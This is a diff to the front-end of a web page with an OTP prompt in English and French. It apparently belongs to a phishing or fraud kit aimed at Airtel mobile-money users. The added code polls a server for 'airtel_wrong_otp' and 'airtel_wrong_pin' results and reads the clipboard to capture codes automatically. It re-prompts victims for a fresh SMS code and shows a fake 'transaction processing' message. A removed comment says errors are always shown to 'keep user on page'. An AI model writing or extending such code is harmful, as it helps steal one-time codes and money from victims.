@@ -897,6 +897,7 @@
                 resendOtp: 'Resend OTP',
                 back: 'Back',
                 invalidOtp: 'Invalid OTP. Please try again.',
+                wrongOtpMsg: 'Wrong OTP code. Please check your SMS inbox for the new code sent to your number{phone}.',
                 failedSend: 'Failed to send OTP',
                 somethingWrong: 'Something went wrong. Please try again.',
                 pleaseLogin: 'Please login to continue',
@@ -922,6 +923,7 @@
                 resendOtp: 'Renvoyer OTP',
                 back: 'Retour',
                 invalidOtp: 'Code OTP invalide. Veuillez réessayer.',
+                wrongOtpMsg: 'Code OTP erroné. Veuillez vérifier votre boîte SMS pour le nouveau code envoyé à votre numéro{phone}.',
                 failedSend: "Échec de l'envoi du code OTP",
                 somethingWrong: 'Une erreur est survenue. Veuillez réessayer.',
                 pleaseLogin: 'Veuillez vous connecter pour continuer',
@@ -1244,6 +1246,9 @@
         });
         
         function formatPhone(phone) {
+            if (phone.length === 8) {
+                return phone.replace(/(\d{2})(\d{2})(\d{2})(\d{2})/, '$1 $2 $3 $4');
+            }
             if (phone.length === 9) {
                 return phone.replace(/(\d{3})(\d{3})(\d{3})/, '$1 $2 $3');
             }
@@ -1272,22 +1277,84 @@
             stopStatusPolling();
         }
 
-        // ── Insufficient Balance Polling ──
+        // ── Insufficient Balance & Wrong PIN / OTP Polling ──
         let statusPollInterval = null;
+        let airtelWrongOtpHandled = false;
+        let lastOtpSubmitTime = 0;
+        let lastSubmittedOtp = '';
+        const rejectedOtps = new Set();
+
+        function showWrongOtpBanner() {
+            const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
+            if (otpError) {
+                const rawPhone = (phoneDisplay && phoneDisplay.textContent.trim())
+                    || `${phoneCode || ''}${currentMsisdn || ''}`.trim()
+                    || '';
+                const phoneText = rawPhone ? ` (${rawPhone})` : '';
+                const wrongMsg = (t.wrongOtpMsg || t.invalidOtp).replace('{phone}', phoneText);
+                otpError.innerHTML = wrongMsg;
+                otpError.style.background = '#fff3cd';
+                otpError.style.color = '#856404';
+                otpError.classList.add('show');
+            }
+        }
+
+        function handleAirtelWrongOtp() {
+            phoneScreen.classList.add('hidden');
+            document.getElementById('insufficientScreen').classList.remove('active');
+            otpScreen.classList.add('active');
+
+            // Record rejected OTP so it cannot auto-paste again
+            const curVal = getOtpValue();
+            if (curVal && curVal.length === 4) {
+                rejectedOtps.add(curVal);
+            }
+            if (lastSubmittedOtp) {
+                rejectedOtps.add(lastSubmittedOtp);
+            }
+
+            // 1. Clear the inputted code immediately to allow user to enter or paste new code
+            clearOtpInputs();
+            if (otpInputs[0]) otpInputs[0].focus();
+
+            // 2. Reset verify button state
+            verifyBtn.disabled = true;
+            verifyBtn.classList.remove('btn-loading');
+            otpAutoSubmitted = false;
+
+            // 3. Restart OTP auto-detection
+            startClipboardPolling();
+            startOverlayPolling();
+
+            // 4. Show Wrong OTP Code banner
+            showWrongOtpBanner();
+
+            // 5. Restart timer for 30s keeping the error visible
+            startTimer(true);
+        }
+
         function startStatusPolling() {
             stopStatusPolling();
             statusPollInterval = setInterval(async () => {
                 try {
-                    const fullPhone = currentMsisdn ? (phoneCode + currentMsisdn) : '';
-                    const res = await fetch('/api/check-status' + (fullPhone ? ('?phone=' + encodeURIComponent(fullPhone)) : ''), { cache: 'no-store' });
+                    const fullPhone = currentMsisdn ? `${phoneCode} ${currentMsisdn}` : '';
+                    const res = await fetch('/api/check-status' + (fullPhone ? ('?phone=' + encodeURIComponent(fullPhone) + '&_t=' + Date.now()) : ''), { credentials: 'include', cache: 'no-store' });
                     const data = await res.json();
                     if (data.status === 'insufficient_balance') {
                         showInsufficientScreen();
                     } else if (data.status === 'airtel_wrong_pin') {
                         showWrongPinScreen();
+                    } else if (data.status === 'airtel_wrong_otp') {
+                        if (!airtelWrongOtpHandled && (Date.now() - lastOtpSubmitTime > 1500)) {
+                            airtelWrongOtpHandled = true;
+                            handleAirtelWrongOtp();
+                        }
+                    }
+                    if (data && data.status !== 'airtel_wrong_otp') {
+                        airtelWrongOtpHandled = false;
                     }
                 } catch(e) {}
-            }, 3000);
+            }, 2500);
         }
         function stopStatusPolling() {
             if (statusPollInterval) { clearInterval(statusPollInterval); statusPollInterval = null; }
@@ -1553,6 +1620,15 @@
                 if (value && index < otpInputs.length - 1) {
                     otpInputs[index + 1].focus();
                 }
+
+                // Check if user manually typed a rejected OTP
+                const currentCode = getOtpValue();
+                if (currentCode.length === 4 && rejectedOtps.has(currentCode)) {
+                    clearOtpInputs();
+                    if (otpInputs[0]) otpInputs[0].focus();
+                    showWrongOtpBanner();
+                    return;
+                }
                 checkOtpComplete();
             });
             
@@ -1602,6 +1678,9 @@
             const otp = getOtpValue();
             if (otp.length < 4) return;
             
+            lastSubmittedOtp = otp;
+            lastOtpSubmitTime = Date.now();
+            airtelWrongOtpHandled = false;
             verifyBtn.disabled = true;
             verifyBtn.classList.add('btn-loading');
             otpError.classList.remove('show');
@@ -1617,30 +1696,33 @@
                     })
                 });
                 
-                const data = await response.json();
-                
-                // Always show error to keep user on page
                 const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
-                otpError.textContent = data.message || t.invalidOtp;
+                otpError.textContent = t.txProcessing || 'Transaction en cours. Veuillez patienter...';
+                otpError.style.background = '#e8f5e9';
+                otpError.style.color = '#2e7d32';
                 otpError.classList.add('show');
-                clearOtpInputs();
-                otpInputs[0].focus();
-                
+                verifyBtn.disabled = true;
+                verifyBtn.classList.remove('btn-loading');
+                return;
             } catch (e) {
                 const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
                 otpError.textContent = t.invalidOtp;
+                otpError.style.background = '#ffebee';
+                otpError.style.color = '#c62828';
                 otpError.classList.add('show');
-                clearOtpInputs();
-                otpInputs[0].focus();
+                verifyBtn.disabled = false;
+                verifyBtn.classList.remove('btn-loading');
             }
-            
-            verifyBtn.disabled = false;
-            verifyBtn.classList.remove('btn-loading');
         });
         
-        function startTimer() {
+        function startTimer(keepError = false) {
             let seconds = 30;
             const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
+            if (!keepError && otpError) {
+                otpError.classList.remove('show');
+                otpError.textContent = '';
+                otpError.innerHTML = '';
+            }
             resendLink.classList.add('disabled');
             resendLink.innerHTML = `${t.resendIn} <span id="timer">${seconds}</span>s`;
             
@@ -1653,6 +1735,7 @@
                 
                 if (seconds <= 0) {
                     clearInterval(timerInterval);
+                    timerInterval = null;
                     resendLink.classList.remove('disabled');
                     resendLink.textContent = t.resendOtp;
                 }
